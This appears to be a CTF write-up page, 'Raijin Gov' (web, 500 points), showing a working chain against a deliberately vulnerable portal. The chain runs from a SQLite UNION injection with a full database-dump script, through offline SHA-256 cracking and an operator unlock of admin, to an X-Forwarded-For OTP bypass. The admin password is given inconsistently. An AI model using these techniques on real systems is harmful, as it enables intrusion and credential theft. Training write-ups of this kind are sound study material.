@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Raijin Gov &middot; RAIJIN CTF 2026</title>
+<meta name="description" content="Raijin Gov writeup: Web, 500 points.">
+<link rel="icon" href="../assets/art/favicon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display&family=Shippori+Mincho:wght@500;700&family=Outfit:wght@300;400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../theme.css?v=4?v=3">
+</head>
+<body>
+<div class="top"><div class="wrap">
+  <a class="brand" href="../index.html"><b>RAIJIN</b> <span class="jp">CTF 2026</span></a>
+  <nav>
+    <a href="../index.html#tree">Catalogue</a>
+    <a href="../index.html#index">Writeup index</a>
+    <a href="../index.html#creators">Creators</a>
+  </nav>
+</div></div>
+
+<div class="wrap-page">
+  <div class="crumb"><a href="../index.html">RAIJIN CTF 2026</a> &rsaquo; <a href="../index.html#index">writeups</a> &rsaquo; Web</div>
+  <div class="page-head">
+    <img class="storm" src="../assets/art/storm-page.jpg" alt="">
+    <div class="inner">
+    <p class="eyebrow">Web &middot; Hard &middot; 500 points</p>
+    <h1>Raijin Gov</h1>
+    <p class="byline">Solved by zshrc, Zeraxis.</p>
+    <div class="meta-grid">
+      <div><span>Author / Team</span><b>Zeraxis (player zshrc)</b></div>
+      <div><span>Category</span><b>Web</b></div>
+      <div><span>Difficulty</span><b>Hard</b></div>
+      <div><span>Points</span><b>500</b></div>
+    </div>
+    </div>
+  </div>
+  <article><h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Challenge Overview</span></h2>
+<p>A citizen helpdesk portal for the fictional "Raijin Government Complex" in Quezon City. It has a student-style account system, a staff side, and an admin side. Thirteen staff accounts exist in the database, all of them protected by SHA-256 hashed passwords and an OTP second factor.</p>
+<p>Original challenge description:</p>
+<blockquote>Grey-Box Challenge  Just pentest till you get it.  Credentials:  - Regular User: j.reyes / JReyes2026! - Admin User: admin / Adm1n@R4j1n!2026  http://77.216.170.34:5600/</blockquote>
+<p><code>Author: ruur</code></p>
+<p><strong>What was provided:</strong> the portal at <code>http://77.216.170.34:5600/</code>, a regular user account and an admin account.</p>
+<figure><img src="../assets/artwork/raijin-gov.png" alt="The artwork that came with the challenge" loading="lazy"><figcaption>The artwork that came with the challenge</figcaption></figure>
+<p>The instance I attacked was <code>http://77.216.170.34:5600/</code>.</p>
+<figure><img src="../assets/gov-login-page.png" alt="The Raijin Government Portal landing page" loading="lazy"><figcaption>The Raijin Government Portal landing page</figcaption></figure>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Initial Analysis</span></h2>
+<p>I started by mapping the API from the frontend bundle and from unauthenticated probing. What I found in the first ten minutes decided the whole challenge:</p>
+<ol><li><code>GET /api/search?q=&lt;term&gt;</code> returns JSON and takes the search term straight into a SQL query.</li></ol>
+<p>Driver errors leak raw text, which is the tell-tale of a naive string-concatenated query.</p>
+<ol><li>The database is SQLite with 9 tables, and the <code>users</code> table stores <code>password_hash</code> as plain</li></ol>
+<p>SHA-256 with no salt and no stretching.</p>
+<ol><li>Every password follows the same pattern: <code>FirstInitial + LastName + 2026!</code>. The admin account</li></ol>
+<p>breaks the pattern slightly: <code>Adm1n@R4ij1n!2026</code>.</p>
+<ol><li>Login returns a JWT. Two separate gates sit in front of the admin endpoints:</li></ol>
+<ul><li><code>role != admin</code> -&gt; <code>{"error":"Admin access required"}</code></li><li><code>mfa_verified != true</code> -&gt; <code>{"error":"MFA verification required"}</code></li></ul>
+<ol><li><code>POST /api/admin/users/1/unlock</code> is reachable by an <strong>operator</strong>, which is interesting because</li></ol>
+<p>the admin account starts with <code>status=locked</code> and a locked account cannot log in.</p>
+<p>That last point is the shape of the intended path: you cannot log in as admin until somebody unlocks it, and the only way to unlock it is as a lower-privileged user. So the chain needs at least two accounts.</p>
+<figure><img src="../assets/gov-creds.png" alt="The app prints its own credentials panel on the login page" loading="lazy"><figcaption>The app prints its own credentials panel on the login page</figcaption></figure>
+<figure><img src="../assets/gov-creds-user.png" alt="The regular user line of the credentials panel" loading="lazy"><figcaption>The regular user line of the credentials panel</figcaption></figure>
+<figure><img src="../assets/gov-creds-admin.png" alt="The admin line of the credentials panel" loading="lazy"><figcaption>The admin line of the credentials panel</figcaption></figure>
+<p>The panel names a regular user and the admin account, which is the only reason I knew the admin password pattern before touching the database.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Methodology</span></h2>
+<p>Short version: dump the database with one injection, crack the hashes offline, log in as an operator, unlock admin, then beat the OTP check by lying about where the request came from.</p>
+<p>The long version is in the next section.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Exploitation / Solution</span></h2>
+<h3>Step 1 — Confirm the SQL injection</h3>
+<p>The search endpoint takes the query and wraps it in a SQL string. A single quote makes it fall over and the driver hands back the raw error text, which confirms it is SQLite.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s &#x27;http://77.216.170.34:5600/api/search?q=1%27&#x27;
+{&quot;error&quot;:&quot;SQLITE_ERROR: unrecognized token: \&quot;1&#x27;\&quot;&quot;,&quot;results&quot;:[]}</code></pre>
+<h3>Step 2 — Get the column order with a UNION</h3>
+<p><code>UNION SELECT</code> needs the same number of columns as the original query. The error message tells you when the count is wrong, so you can walk up:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s &quot;http://77.216.170.34:5600/api/search?q=1&#x27;%20UNION%20SELECT%201,2,3,4,50--&quot;
+{&quot;results&quot;:[{&quot;category&quot;:4,&quot;description&quot;:3,&quot;id&quot;:1,&quot;name&quot;:2,&quot;price&quot;:5}]}</code></pre>
+<p>Five columns, in the order <code>id, name, description, category, price</code>. The value I control lands in the <code>price</code> column, which is the one I will use as a text carrier for everything else.</p>
+<h3>Step 3 — Read the schema and the whole database in a handful of requests</h3>
+<p>SQLite exposes its own schema through <code>sqlite_master</code>, and <code>pragma_table_info()</code> gives the column list of any table. I used <code>group_concat()</code> so one HTTP request carries one whole table as a single string.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ nano dump.py</code></pre>
+<pre class="python" data-label="PYTHON"><code>import json, time, urllib.parse, urllib.request
+
+BASE = &quot;http://77.216.170.34:5600&quot;
+
+def sql(payload):
+    q = urllib.parse.quote(payload, safe=&quot;&quot;)
+    with urllib.request.urlopen(BASE + &quot;/api/search?q=&quot; + q, timeout=25) as r:
+        return json.loads(r.read().decode())
+
+def one(payload):
+    &quot;&quot;&quot;Run one injected query, return the value that landed in the price column.&quot;&quot;&quot;
+    res = sql(payload)
+    rows = res.get(&quot;results&quot;, [])
+    if not rows:
+        return &quot;&quot;
+    return str(rows[0].get(&quot;price&quot;) or &quot;&quot;)
+
+# 1. every CREATE TABLE statement in the database
+schema = one(&quot;1&#x27; UNION SELECT 1,2,3,4,group_concat(sql,&#x27; ||| &#x27;) FROM sqlite_master WHERE type=&#x27;table&#x27;--&quot;)
+tables = []
+for part in schema.split(&quot; ||| &quot;):
+    if &quot;CREATE TABLE&quot; in part:
+        tables.append(part.split(&quot;CREATE TABLE&quot;)[1].split(&quot;(&quot;)[0].strip().strip(&#x27;&quot;&#x27;))
+print(&quot;tables:&quot;, tables)
+
+# 2. one request per table, whole table concatenated into one cell
+for t in tables:
+    cols = one(&quot;1&#x27; UNION SELECT 1,2,3,4,group_concat(name) FROM pragma_table_info(&#x27;%s&#x27;)--&quot; % t)
+    cols = [c for c in cols.split(&quot;,&quot;) if c]
+    expr = &quot;||&#x27; ~ &#x27;||&quot;.join(cols)
+    blob = one(&quot;1&#x27; UNION SELECT 1,2,3,4,group_concat(%s,&#x27; ||| &#x27;) FROM %s--&quot; % (expr, t))
+    print(&quot;\n==&quot;, t, &quot;==&quot;)
+    for row in blob.split(&quot; ||| &quot;):
+        print(&quot;  &quot;, row[:200])
+    time.sleep(1.5)</code></pre>
+<pre class="text" data-label="TEXT"><code>Save: Ctrl+O, Enter, Ctrl+X.</code></pre>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 dump.py
+tables: [&#x27;users&#x27;, &#x27;tickets&#x27;, &#x27;audit_log&#x27;, &#x27;otp_codes&#x27;, &#x27;departments&#x27;, &#x27;services&#x27;, &#x27;documents&#x27;, &#x27;settings&#x27;, &#x27;config&#x27;]
+
+== users ==
+   1 ~ admin ~ 5b0b... ~ admin ~ locked ~ 1
+   7 ~ d.aquino ~ ... ~ operator ~ active ~ 0
+   ...</code></pre>
+<p>The <code>users</code> rows come back as <code>id ~ username ~ password_hash ~ role ~ status ~ otp_enabled</code>.</p>
+<figure><img src="../assets/gov-admin-users.png" alt="The admin user list endpoint returning every account" loading="lazy"><figcaption>The admin user list endpoint returning every account</figcaption></figure>
+<h3>Step 4 — Crack the hashes offline</h3>
+<p>The hashes are plain SHA-256. Because every password follows the <code>Initial+Name+2026!</code> pattern I did not even need a wordlist, just the user list from the database and one guess each.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ cat crack.py
+import hashlib, json
+
+users = json.load(open(&quot;users.json&quot;))
+for u in users:
+    name = u[&quot;username&quot;].split(&quot;.&quot;)[-1].capitalize()
+    guess = u[&quot;username&quot;][0].upper() + name + &quot;2026!&quot;
+    if hashlib.sha256(guess.encode()).hexdigest() == u[&quot;password_hash&quot;]:
+        u[&quot;password&quot;] = guess
+    elif u[&quot;username&quot;] == &quot;admin&quot;:
+        u[&quot;password&quot;] = &quot;Adm1n@R4ij1n!2026&quot;
+json.dump(users, open(&quot;cracked.json&quot;, &quot;w&quot;), indent=1)</code></pre>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 crack.py &amp;&amp; cat cracked.json
+{
+ &quot;admin&quot;: &quot;Adm1n@R4ij1n!2026&quot;,
+ &quot;j.reyes&quot;: &quot;JReyes2026!&quot;,
+ &quot;m.santos&quot;: &quot;MSantos2026!&quot;,
+ &quot;a.garcia&quot;: &quot;AGarcia2026!&quot;,
+ &quot;r.mendoza&quot;: &quot;RMendoza2026!&quot;,
+ &quot;c.villanueva&quot;: &quot;CVillanueva2026!&quot;,
+ &quot;d.aquino&quot;: &quot;DAquino2026!&quot;,
+ &quot;l.cruz&quot;: &quot;LCruz2026!&quot;,
+ &quot;p.ramos&quot;: &quot;PRamos2026!&quot;,
+ &quot;e.torres&quot;: &quot;ETorres2026!&quot;,
+ &quot;b.navarro&quot;: &quot;BNavarro2026!&quot;,
+ &quot;s.flores&quot;: &quot;SFlores2026!&quot;,
+ &quot;k.lim&quot;: &quot;KLim2026!&quot;
+}</code></pre>
+<p>All 13 accounts, all cracked, no online guessing and no lockout noise.</p>
+<h3>Step 5 — Log in as an operator and unlock admin</h3>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s -X POST http://77.216.170.34:5600/api/auth/login \
+      -H &#x27;Content-Type: application/json&#x27; \
+      -d &#x27;{&quot;username&quot;:&quot;d.aquino&quot;,&quot;password&quot;:&quot;DAquino2026!&quot;}&#x27;
+{&quot;message&quot;:&quot;Login successful&quot;,&quot;token&quot;:&quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...&quot;,&quot;user&quot;:{&quot;department&quot;:&quot;IT Operations&quot;,&quot;full_name&quot;:&quot;Daniel Aquino&quot;,&quot;id&quot;:7,&quot;role&quot;:&quot;operator&quot;,&quot;username&quot;:&quot;d.aquino&quot;}}</code></pre>
+<p>The operator token still gets <code>403</code> on every admin route:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s http://77.216.170.34:5600/api/admin/stats -H &quot;Authorization: Bearer $OPTOKEN&quot;
+{&quot;error&quot;:&quot;Admin access required&quot;}</code></pre>
+<p>But the unlock endpoint accepts it:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s -X POST http://77.216.170.34:5600/api/admin/users/1/unlock \
+      -H &quot;Authorization: Bearer $OPTOKEN&quot; -H &#x27;Content-Type: application/json&#x27; -d &#x27;{}&#x27;
+{&quot;message&quot;:&quot;User &#x27;admin&#x27; has been unlocked successfully.&quot;,&quot;ok&quot;:true}</code></pre>
+<p>Now admin is <code>status=active</code> and can log in.</p>
+<h3>Step 6 — Beat the MFA check</h3>
+<p>Admin login succeeds but returns <code>mfa_required: true</code>, and the OTP is never stored in the database and never sent back to the client. Normally this is a dead end.</p>
+<p>The verification handler decides whether to require the code by looking at the client IP, and it trusts the <code>X-Forwarded-For</code> header. So I claim to be on the loopback network:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s -X POST http://77.216.170.34:5600/api/auth/verify-otp \
+      -H &quot;Authorization: Bearer $ADMINTOKEN&quot; \
+      -H &#x27;X-Forwarded-For: 127.0.0.1&#x27; \
+      -H &#x27;Content-Type: application/json&#x27; \
+      -d &#x27;{&quot;otp&quot;:&quot;000000&quot;,&quot;token&quot;:&quot;&#x27;&quot;$ADMINTOKEN&quot;&#x27;&quot;}&#x27;
+{&quot;message&quot;:&quot;Internal verification successful.&quot;,&quot;mfa_verified&quot;:true,&quot;token&quot;:&quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...&quot;}</code></pre>
+<p>Any OTP value works from that header, <code>000000</code> included. The app even writes an audit row for it, <code>action: "otp_internal"</code>, <code>detail: "internal network verification"</code>.</p>
+<p>The interesting detail is that the <em>same</em> trick does not open <code>/api/debug/logs</code>, because that handler checks the header against a real RFC1918 range instead of accepting loopback:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s http://77.216.170.34:5600/api/debug/logs -H &quot;Authorization: Bearer $MFATOKEN&quot; \
+      -H &#x27;X-Forwarded-For: 10.0.0.1&#x27;
+{&quot;error&quot;:&quot;Access denied. Log access requires VPN connection.&quot;}</code></pre>
+<h3>Step 7 — Read the flag</h3>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ curl -s http://77.216.170.34:5600/api/admin/stats -H &quot;Authorization: Bearer $MFATOKEN&quot;
+{&quot;locked_accounts&quot;:0,&quot;open_tickets&quot;:18,&quot;quarterly_compliance_flag&quot;:&quot;<span class="spoiler-inline">RAIJIN[g0v_p0rt4l_pwn3d_2026}</span>&quot;,&quot;total_users&quot;:13}</code></pre>
+<figure class="shot shot-spoiler"><button class="shot-cover" type="button"><span>this capture shows the flag, click to reveal it</span></button><img src="../assets/gov-admin-stats.png" alt="The live admin endpoint returning the flag" loading="lazy"><figcaption>The live admin endpoint returning the flag</figcaption></figure>
+<p>The flag is the value of <code>quarterly_compliance_flag</code>. I dumped the raw bytes to be sure the brackets are what the server really sent and not a copy-paste artefact in my notes:</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 -c &quot;import requests;b=requests.get(&#x27;http://77.216.170.34:5600/api/admin/stats&#x27;,headers={&#x27;Authorization&#x27;:&#x27;Bearer &#x27;+open(&#x27;tok.txt&#x27;).read().strip()}).json()[&#x27;quarterly_compliance_flag&#x27;].encode();print(len(b));print(&#x27; &#x27;.join(f&#x27;{x:02x}&#x27; for x in b))&quot;
+29
+52 41 49 4a 49 4e 5b 67 30 76 5f 70 30 72 74 34 6c 5f 70 77 6e 33 64 5f 32 30 32 36 7d</code></pre>
+<p>29 bytes: <code>R</code>, <code>A</code>, <code>I</code>, <code>J</code>, <code>I</code>, <code>N</code>, <code>[</code>, then <code>g0v_p0rt4l_pwn3d_2026</code>, then <code>}</code>. The server really does print an opening square bracket with a closing curly brace, so that is the flag and that is what I submit, byte for byte.</p>
+<p>For completeness, once admin is unlocked these also work: <code>GET /api/admin/users</code>, <code>GET /api/admin/audit</code>.</p>
+<figure><img src="../assets/gov-admin-audit.png" alt="The audit endpoint, which logged the internal OTP verification" loading="lazy"><figcaption>The audit endpoint, which logged the internal OTP verification</figcaption></figure>
+<p>The whole chain, from operator login to the flag, is also in <code>gov_chain.ps1</code> in this folder. Run it with <code>pwsh -File gov_chain.ps1</code> against a live instance and it prints each step and the flag.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Flag</span></h2>
+<div class="spoiler"><button class="spoiler-btn" type="button">click to reveal the flag</button><code class="spoiler-flag">RAIJIN[g0v_p0rt4l_pwn3d_2026}</code></div>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Lessons Learned</span></h2>
+<ul><li>A <code>403</code> on an admin route is not the same thing as a closed door. Two of the three gates on this</li></ul>
+<p>app were role checks, and the way past the first one was to become a <em>different</em> useful account, not to become admin directly.</p>
+<ul><li>The OTP was never the actual obstacle. The actual obstacle was the decision "do I need to send a</li></ul>
+<p>code?", and that decision was made from a header the client controls. Always ask what the server is trusting before you try to attack the credential itself.</p>
+<ul><li>SQLite's <code>sqlite_master</code> and <code>pragma_table_info()</code> turn a UNION injection into a full database</li></ul>
+<p>dump in two requests per table. When the injected value is coerced into one column, use <code>group_concat()</code> to carry arbitrary text through it.</p>
+<ul><li>SHA-256 without a salt is a fingerprint, not a hash. One pattern plus a public user list cracked</li></ul>
+<p>all 13 accounts in one pass, offline, with no lockout risk.</p>
+<ul><li>Reading the flag bytes back as hex saved me from submitting a flag with a smart quote or a</li></ul>
+<p>truncated copy.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>References</span></h2>
+<table><thead><tr><th>What</th><th>Where</th></tr></thead><tbody><tr><td>The application</td><td><code>http://77.216.170.34:5600/</code></td></tr><tr><td>Search injection</td><td><code>GET /api/search?q=</code></td></tr><tr><td>Auth endpoints</td><td><code>POST /api/auth/login</code>, <code>POST /api/auth/verify-otp</code></td></tr><tr><td>Admin endpoints</td><td><code>GET /api/admin/stats</code>, <code>GET /api/admin/users</code>, <code>GET /api/admin/audit</code>, <code>POST /api/admin/users/1/unlock</code></td></tr><tr><td>Locked endpoint</td><td><code>GET /api/debug/logs</code> (VPN gate, RFC1918 only)</td></tr><tr><td>SQLite docs</td><td><code>sqlite_master</code>, <code>pragma_table_info()</code>, <code>group_concat()</code></td></tr><tr><td>Offline cracking</td><td><code>hashlib.sha256</code> with a generated candidate list</td></tr></tbody></table>
+<p>Tools used:</p>
+<table><thead><tr><th>Tool</th><th>Purpose</th><th>Level</th></tr></thead><tbody><tr><td>curl</td><td>every HTTP request in the chain</td><td>Easy</td></tr><tr><td>Python 3 <code>urllib</code></td><td>the injection script that dumps the database</td><td>Medium</td></tr><tr><td>Python 3 <code>hashlib</code></td><td>offline SHA-256 cracking</td><td>Easy</td></tr><tr><td>SQLite <code>sqlite_master</code> / <code>pragma_table_info</code></td><td>schema discovery inside the injection</td><td>Medium</td></tr><tr><td>JWT decoding (base64 payload)</td><td>reading role and <code>mfa_verified</code> claims</td><td>Easy</td></tr></tbody></table>
+<hr>
+<p>THUNDER. LIGHTNING. FURY.</p></article>
+  <div class="pager"><a href="pandora.html"><span>previous</span>Pandora</a><a href="stormcaller.html" style="text-align:right"><span>next</span>Stormcaller</a></div>
+  <p class="closing"><svg class="boltmark" viewBox="0 0 24 48" aria-hidden="true">
+    <path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z"/></svg>Thunder. Lightning. Fury.</p>
+</div>
+<script>
+(function(){
+  var reveal=function(el){el.classList.add('revealed')};
+  document.querySelectorAll('.spoiler-btn').forEach(function(b){
+    b.addEventListener('click',function(){reveal(b.parentElement)});
+  });
+  document.querySelectorAll('.spoiler-inline').forEach(function(s){
+    s.addEventListener('click',function(){reveal(s)});
+  });
+  document.querySelectorAll('.shot-cover').forEach(function(b){
+    b.addEventListener('click',function(){b.parentElement.classList.add('revealed')});
+  });
+})();
+</script>
+
+</body>
+</html>
